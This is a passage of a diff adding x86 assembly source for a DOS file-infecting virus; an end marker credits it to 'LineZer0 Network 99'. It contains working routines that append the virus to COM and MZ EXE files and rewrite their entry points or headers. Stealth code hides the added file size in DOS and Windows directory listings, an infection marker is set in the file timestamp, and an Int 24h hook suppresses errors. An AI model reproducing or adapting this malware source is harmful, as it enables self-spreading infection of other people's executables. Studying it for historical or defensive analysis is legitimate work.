+
+    mov cl, [bx+16h]	 			;CH = low-order byte of file time
+    and cl, 00011111b 				;ch = seconds of file time
+    cmp cl, 1dh		 			;Infected (seconds equal to 58)?
+    jne dta_exit				;Not infected? Jump to filesiz_exit
+
+    push si
+    lea si, [bx+1eh]	 			;si = offset of filename
+
+    call SearchDott
+    pop si 		 			;pop si from stack
+
+TestComDTA:
+    cmp ax,'OC'				        ;com executable?
+    jne testexedta		 		;not equal, jmp to testexe
+    cmp cl, 'M'
+    jne dta_exit
+    jmp stealthdtasize
+
+TestExeDTA:
+    cmp ax, 'XE'             			;exe executable?
+    jne dta_exit
+    cmp cl, 'E'
+    jne dta_exit
+
+stealthdtasize:
+    sub word ptr es:[bx + 1ah], (heap - start)
+
+dta_exit:
+    pop di es ds
+    popa
+    popf
+
+no_files:   
+    retf 2
+
+;--------------------------------------------------------------------------------------;
+;******************************  WIN size stealth routine  ****************************;
+;--------------------------------------------------------------------------------------;
+
+winsizestealth:
+    .386
+
+    pushf
+    call dword ptr cs:[GoodInt21h-start]	;puts in es:di the Find Data Record
+    pushf					;save all regs/flags
+    pusha
+    push ds es
+    
+    jc win_exit					;error with int call, then exit routine
+
+    push es					;make es equal to ds							
+    pop ds
+
+    mov ax, si					;if si equals 1 then its dos-file
+    cmp ax, 1					;time, else windows file time
+    je dostime
+
+wintime:
+    mov ax, 71a7h				;convert Qword file time 
+    xor bl, bl					;to Dos file time
+    mov si, di					;ds:si holds qword file time
+    add si, 14h
+    pushf
+    call dword ptr cs:[GoodInt21h-start]	;returns in cx the dos file time
+    jmp timecheck
+
+dostime:
+    mov cx, word ptr es:[di + 14h]
+
+timecheck:
+    and cl, 00011111b				;cl = seconds of file time
+    cmp cl, 1dh		 			;Infected (seconds equal to 58) ?
+    jne win_exit				;Not infected? Jump to win_exit
+   
+    push si
+    lea si, [di + 2ch]				;load start of long file name in si
+
+    call SearchDott
+
+    pop si 		 			;pop si from stack
+
+TestComWin:
+    cmp ax,'OC'				        ;com executable?
+    jne testexewin		 		;not equal, jmp to testexe
+    cmp cl, 'M'
+    jne win_exit
+    jmp stealthwinsize
+
+TestExeWin:
+    cmp ax, 'XE'             			;exe executable?
+    jne win_exit
+    cmp cl, 'E'
+    jne win_exit
+
+StealthWinSize:
+    sub word ptr es:[di+20h], (heap - start)
+    sbb word ptr es:[di+22h], 0
+
+win_exit:
+    pop es ds
+    popa
+    popf
+
+    .286
+
+    retf 2
+
+;--------------------------------------------------------------------------------------;
+;*******************************  SearchDott routine  *********************************;
+;--------------------------------------------------------------------------------------;
+
+SearchDott:
+    lodsb			 		;al contains byte of filename
+    cmp al, '.'              			;found dott in filename?
+    jne SearchDott				;not equal, look further
+
+    cld
+    lodsw			 	        ;ax  holds first 2 bytes of ext
+    xchg ax, cx				 	;cx  holds first 2 bytes of ext
+    cld
+    lodsb			 		;al holds 3rd byte of ext
+    xchg ax,cx		 			;cl holds 3rd, ax first 2 bytes of ext
+    ret
+
+;--------------------------------------------------------------------------------------;
+;******************************  TimeStealth routine  *********************************;
+;--------------------------------------------------------------------------------------;
+
+TimeStealth:
+    pushf
+    call dword ptr cs:[GoodInt21h-start]	;puts in es:di the Find Data Record
+
+    pushf					;save all regs/flags
+    pusha
+    push ds es
+ 
+    and cl, 00011111b				;cl = seconds of file time
+    cmp cl, 1dh		 			;Infected (seconds equal to 58) ?
+    jne time_exit				;Not infected? Jump to time_exit
+
+    and cx, 11100000b
+    add cl, byte ptr cs:[timestamp - start]
+
+Time_exit:
+    pop es ds
+    popa
+    popf
+
+    retf 2
+
+;======================================================================================;
+;--------------------------------------------------------------------------------------;
+;******************************  main infection routine  ******************************;
+;--------------------------------------------------------------------------------------;
+;======================================================================================;
+
+Execute_Infect:
+    pusha					;save all the registers and
+    push ds es					;save ds and es on stack
+
+    push ds					;standard interupt hooking routine
+    xor ax, ax
+    mov ds, ax
+
+    lea ax, MyInt24h				;hook interupt 24h to intercept error 
+    mov bx, cs					;messages
+    cli
+    xchg word ptr ds:[24h*4], ax
+    xchg word ptr ds:[24h*4 +2], bx
+    mov word ptr cs:[GoodInt24h-start], ax
+    mov word ptr cs:[GoodInt24h-start + 2], bx
+    sti
+   
+    pop ds					;return original ds value
+  
+    mov ax, 4300h				;get fileattributes (ds:dx holds pointer to
+    int 21h					;file name)
+
+    push dx ds cx				;save file attributes on stack
+
+    mov ax, 4301h				;clear file attributes
+    xor cx, cx
+    int 21h  
+
+    jnc NoErrors
+    jmp FileError
+
+NoErrors:
+    mov ax, 3d02h				;open file
+    int 21h
+    jnc Opened
+    jmp FileError
+
+Opened:
+    xchg ax, bx					;put file handle into bx
+    push cs cs
+    pop ds es					;ds = es = cs
+
+    mov ax, 5700h				;get file time and date
+    int 21h
+
+    push cx dx					;save file time and date
+
+    mov ah, 3fh					;read from file
+    mov dx, Header-start			;the file-header	
+    mov cx, 1ch					
+    int 21h
+
+    cmp word ptr cs:[Header-start], 'MZ'	;check for exe
+    jne CheckAgain
+    jmp InfectExe
+
+CheckAgain:
+    cmp word ptr cs:[Header-start], 'ZM'	;check for exe
+    jne SysCheck
+    jmp InfectExe
+
+Syscheck:
+    cmp word ptr cs:[Header-start], 0ffffh 	;check for sysfile cause we cant
+    jne InfectCom				;infect those
+    jmp CloseFile    
+
+Header db 0cdh,20h,1ah dup(?)
+						      
+;--------------------------------------------------------------------------------------;
+;******************************  com infection routine  *******************************;
+;--------------------------------------------------------------------------------------;
+
+InfectCom:
+    mov ax, 4202h				;move file pointer to end of file
+    xor cx, cx
+    cwd
+    int 21h					;ax holds file size
+    cmp dx, 0
+    jna DontJump
+    jmp CloseFile
+
+DontJump:
+    push ax					;save file size
+    sub ax, (heap - start) + 3			;ax - virussize - 3
+    cmp ax, word ptr cs:[(header-start)+1]	;= jump size ?
+    pop ax					;restore file size
+    jne ReadyToInfect				;not equal..then infect
+    jmp CloseFile				;else close the file
+
+ReadyToInfect:
+    mov word ptr cs:[who-start], 'OC'		;mark file as COM
+    sub ax, 3					;calculate jmp size
+    mov word ptr cs:[(newjmp-start) + 1], ax	;put jmp size into jmp buffer
+
+    add ax, 3					;find end of file again
+
+    mov ah, 40h 				;write virus to end of file
+    mov dx, start-start					
+    mov cx, heap - start				
+    int 21h
+ 
+    mov ax, 4200h				;find beginning of file			
+    xor cx, cx
+    cwd 
+    int 21h
+
+    mov ah, 40h					;write jmpbuffer to file
+    mov dx, newjmp-start
+    mov cx, 3
+    int 21h
+
+    pop dx cx
+
+    push cx
+    and cl, 00011111b
+    mov byte ptr cs:[timestamp-start], cl
+    pop cx
+
+    and cl, 11100000b   			;set seconds to 58 (stealth marker)  
+    add cl, 1dh 
+    jmp SetTime
+
+newjmp db 0e9h, 0, 0
+
+;--------------------------------------------------------------------------------------;
+;******************************  exe infection routine  *******************************;
+;--------------------------------------------------------------------------------------;
+
+InfectExe:
+    cmp word ptr cs:[header-start+18h], 40h  	;check if this is a PE or NE file
+    jb NoNePe
+    jmp CloseFile
+
+NoNePe:
+    cmp word ptr cs:[header-start +1ah], 0	;check for overlays
+    je NoOverlays
+    jmp CloseFile
+
+NoOverlays:
+    cmp word ptr cs:[header-start + 12h], 'UC'	;check if already infected
+    jne ExeNotInfected
+    jmp CloseFile
+
+ExeNotInfected:
+    mov word ptr cs:[who-start], 'XE'		;mark file as EXE
+
+    mov ax, word ptr cs:[header-start + 0eh]	;save important header parts
+    mov word ptr cs:[save_ss-start], ax
+    mov ax, word ptr cs:[header-start + 10h]
+    mov word ptr cs:[save_sp-start], ax
+    mov ax, word ptr cs:[header-start + 16h]
+    mov word ptr cs:[save_cs-start], ax
+    mov ax, word ptr cs:[header-start + 14h]
+    mov word ptr cs:[save_ip-start], ax
+ 
+    mov ax, 4202h				;find end of file
+    xor cx, cx
+    cwd
+    int 21h
+
+    push bx					;save file handle
+    push ax dx					;save file size
+
+    mov bx, word ptr cs:[header-start + 8h]	;calculate header size by
+    shl bx, 4					;multiplying with 16
+
+    sub ax, bx					;ax holds filesize-headersize = jmp size
+    sbb dx, 0
+    mov cx, 16
+    div cx					;divide again by 16 to get number of segments
+
+    mov word ptr cs:[header-start + 14h], dx	;fill out new header info
+    mov word ptr cs:[header-start + 16h], ax
+    mov word ptr cs:[header-start + 0eh], ax
+    mov word ptr cs:[header-start + 10h], 0fffeh  
+    mov word ptr cs:[header-start + 12h], 'UC'
+
+    pop dx ax 
+
+    add ax, heap - start			;calculate new pageCnt and PartPag
+    adc dx, 0
+    mov cx, 512
+    div cx
+    inc ax
+  
+    mov word ptr cs:[header-start + 4h], ax	;and save the values in the header
+    mov word ptr cs:[header-start + 2h], dx
+
+    pop bx					;pop file handle
+  
+    mov ah, 40h					;write virus to eof
+    mov cx, heap - start
+    mov dx, start-start
+    int 21h
+
+    mov ax, 4200h				;search for beginnig of file
+    xor cx, cx
+    cwd
+    int 21h
+
+    mov ah, 40h					;write modified header 
+    mov dx, Header-start
+    mov cx, 1ch
+    int 21h
+
+    pop dx cx    
+
+    push cx
+    and cl, 00011111b
+    mov byte ptr cs:[timestamp-start], cl
+    pop cx
+
+    and cl, 11100000b   			;set seconds to 58 (stealth marker)  
+    add cl, 1dh 
+    jmp SetTime
+
+;--------------------------------------------------------------------------------------;
+;**********************************  int24h routine  **********************************;
+;--------------------------------------------------------------------------------------;
+
+MyInt24h:
+    iret
+
+GoodInt24h dd ?
+
+;--------------------------------------------------------------------------------------;
+;********************************  close file routine  ********************************;
+;--------------------------------------------------------------------------------------;
+
+CloseFile:
+    pop dx cx
+
+SetTime:
+    mov ax, 5701h				;restore date and time
+    int 21h
+
+    mov ah, 3eh					;close file
+    int 21h
+
+    mov ax, 5700h
+    int 21h
+
+FileError:
+    pop cx ds dx
+
+    mov ax, 4301h				;restore file attributes
+    int 21h
+
+    xor ax, ax
+    mov ds, ax
+
+    mov ax, word ptr cs:[GoodInt24h-start]	;restore int24h 
+    mov bx, word ptr cs:[GoodInt24h-start+2]
+    cli
+    mov word ptr ds:[24h*4], ax
+    mov word ptr ds:[24h*4 + 2], bx
+    sti
+
+    pop es ds
+    popa
+
+    jmp return
+
+who       db 'OC'
+timestamp db 0
+
+heap:
+
+end begin
+
+=-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
  
